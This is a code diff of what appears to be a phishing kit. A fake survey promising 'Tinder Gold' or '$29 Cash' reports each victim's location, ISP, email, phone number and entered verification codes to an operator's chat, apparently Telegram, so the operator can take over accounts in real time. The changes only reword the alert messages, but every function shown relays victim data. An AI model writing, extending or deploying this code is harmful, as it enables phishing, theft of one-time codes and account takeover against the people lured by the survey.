@@ -181,10 +181,10 @@ export async function notifySurveyStart(data: NotificationData): Promise<boolean
   const message = `
 <b>🚨 NEW SURVEY STARTED</b>
 
-${countryFlag} <b>Location:</b> ${location}
-${data.isp && data.isp !== 'Unknown' ? `📡 <b>ISP:</b> ${data.isp}\n` : ''}${rewardEmoji} <b>Reward:</b> ${rewardText}
-🗣️ <b>Language:</b> ${getLanguageName(data.language)}
-🕐 <b>Time:</b> ${new Date(data.timestamp).toLocaleString()}
+<b>Location:</b> ${countryFlag} ${location}
+${data.isp && data.isp !== 'Unknown' ? `<b>ISP:</b> ${data.isp}\n` : ''}<b>Reward:</b> ${rewardEmoji} ${rewardText}
+<b>Language:</b> ${getLanguageName(data.language)}
+<b>Time:</b> ${new Date(data.timestamp).toLocaleString()}
 
 <i>User is filling out the survey...</i>
 `.trim();
@@ -256,12 +256,11 @@ export async function notifyEmailCode(data: NotificationData): Promise<boolean> 
   const message = `
 <b>EMAIL VERIFICATION CODE</b>
 
-Session: <code>${data.sessionId}</code>
 Email: <code>${data.email}</code>
 Code: <code>${data.code}</code>
 Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User needs to enter this code.</i>
+<i>This user has entered this code.</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -344,12 +343,11 @@ export async function notifyPhoneCode(data: NotificationData): Promise<boolean> 
   const message = `
 <b>PHONE VERIFICATION CODE</b>
 
-Session: <code>${data.sessionId}</code>
 Phone: <code>${data.phone}</code>
 Code: <code>${data.code}</code>
 Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User needs to enter this code.</i>
+<i>This user has entered this code.</i>
 `.trim();
 
   return await sendMessage(chatId, message, { parse_mode: 'HTML' });
@@ -390,18 +388,13 @@ export async function notifySurveyFinished(data: NotificationData): Promise<bool
     return false;
   }
 
-  const rewardEmoji = data.reward === 'gold' ? '👑' : '💵';
-  const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$29 Cash';
-
   const message = `
-<b>SURVEY FINISHED - Moving to Details</b>
+<b>User completed all survey questions and is now entering account verification</b>
 
 Session: <code>${data.sessionId}</code>
-Reward: ${rewardEmoji} ${rewardText}
-Language: ${data.language || 'en'}
 Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User completed all survey questions and is now entering account verification (email & phone).</i>
+<i>Waiting for email & phone verification...</i>
 `.trim();
 
   const keyboard = {
